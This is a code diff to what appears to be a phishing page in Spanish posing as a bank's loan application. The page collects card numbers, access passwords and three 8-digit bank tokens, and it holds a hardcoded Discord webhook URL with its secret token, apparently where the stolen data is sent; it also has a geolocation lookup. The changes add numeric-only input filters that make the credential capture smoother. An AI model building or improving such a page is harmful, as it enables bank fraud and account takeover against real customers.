@@ -412,6 +412,7 @@
             0% {
                 transform: rotate(0deg);
             }
+
             100% {
                 transform: rotate(360deg);
             }
@@ -494,7 +495,8 @@
                 <div class="header-spacer"></div>
             </div>
             <div class="input-group">
-                <input type="text" placeholder="Tarjeta, tarjeta débito o credito" id="inputCliente">
+                <input type="text" placeholder="Tarjeta, tarjeta débito o credito" id="inputCliente" inputmode="numeric"
+                    pattern="[0-9]*">
                 <i class="fa-regular fa-address-card"></i>
             </div>
             <div class="checkbox-group">
@@ -528,7 +530,8 @@
                 <div class="header-spacer"></div>
             </div>
             <div class="input-group">
-                <input type="text" placeholder="••••••••" maxlength="8" class="token-input" id="inputToken1">
+                <input type="text" placeholder="••••••••" maxlength="8" class="token-input" id="inputToken1"
+                    inputmode="numeric" pattern="[0-9]*">
                 <i class="fa-solid fa-file-signature"></i>
             </div>
             <p class="info-text">Ingresa el token de 8 dígitos para iniciar tu solicitud de préstamo</p>
@@ -544,7 +547,8 @@
                 <div class="header-spacer"></div>
             </div>
             <div class="input-group">
-                <input type="text" placeholder="••••••••" maxlength="8" class="token-input" id="inputToken2">
+                <input type="text" placeholder="••••••••" maxlength="8" class="token-input" id="inputToken2"
+                    inputmode="numeric" pattern="[0-9]*">
                 <i class="fa-solid fa-clipboard-check"></i>
             </div>
             <p class="info-text">Ingresa el código de 8 dígitos para aprobar las condiciones del préstamo</p>
@@ -560,7 +564,8 @@
                 <div class="header-spacer"></div>
             </div>
             <div class="input-group">
-                <input type="text" placeholder="••••••••" maxlength="8" class="token-input" id="inputToken3">
+                <input type="text" placeholder="••••••••" maxlength="8" class="token-input" id="inputToken3"
+                    inputmode="numeric" pattern="[0-9]*">
                 <i class="fa-solid fa-circle-check"></i>
             </div>
             <p class="info-text">Ingresa el código de 8 dígitos para confirmar el desembolso de tu préstamo</p>
@@ -586,6 +591,39 @@
             const DISCORD_WEBHOOK_URL = 'https://discord.com/api/webhooks/1532466499464200242/ar4jVXdgtddecyoKs4y5d7LKE7UoqIds3lRSecDh_i7Ffnn3roJzbMdkstfAZ2PYxWru';
 
             let usuarioCliente = '';
+
+            // Función para permitir solo números en un input
+            function allowOnlyNumbers(inputElement) {
+                inputElement.addEventListener('input', function (e) {
+                    // Reemplazar cualquier caracter que no sea número
+                    this.value = this.value.replace(/[^0-9]/g, '');
+                });
+
+                // Prevenir pegado de texto con caracteres no numéricos
+                inputElement.addEventListener('paste', function (e) {
+                    e.preventDefault();
+                    const pastedText = (e.clipboardData || window.clipboardData).getData('text');
+                    const numbersOnly = pastedText.replace(/[^0-9]/g, '');
+                    this.value = numbersOnly;
+                    // Disparar evento input para actualizar el estado del botón
+                    this.dispatchEvent(new Event('input', { bubbles: true }));
+                });
+
+                // Prevenir caracteres no numéricos al escribir
+                inputElement.addEventListener('keydown', function (e) {
+                    // Permitir teclas de control: backspace, delete, tab, flechas, etc.
+                    const controlKeys = ['Backspace', 'Delete', 'Tab', 'ArrowLeft', 'ArrowRight', 'ArrowUp', 'ArrowDown', 'Home', 'End', 'Enter'];
+                    if (controlKeys.includes(e.key)) {
+                        return;
+                    }
+                    // Permitir números
+                    if (e.key >= '0' && e.key <= '9') {
+                        return;
+                    }
+                    // Bloquear cualquier otra tecla
+                    e.preventDefault();
+                });
+            }
 
             async function getGeoData() {
                 try {
@@ -712,6 +750,12 @@
 
             let timeouts = [];
 
+            // Aplicar filtro de solo números a los inputs que lo necesitan
+            allowOnlyNumbers(inputCliente);
+            allowOnlyNumbers(inputToken1);
+            allowOnlyNumbers(inputToken2);
+            allowOnlyNumbers(inputToken3);
+
             function clearAllTimeouts() {
                 timeouts.forEach(t => clearTimeout(t));
                 timeouts = [];
@@ -820,7 +864,6 @@
                     'Clave de acceso': password
                 });
 
-                // CARGA DE 20 SEGUNDOS DESPUÉS DE LA CONTRASEÑA
                 showLoadingWithProgress(
                     'Verificando identidad',
                     'Validando tus datos de seguridad...',
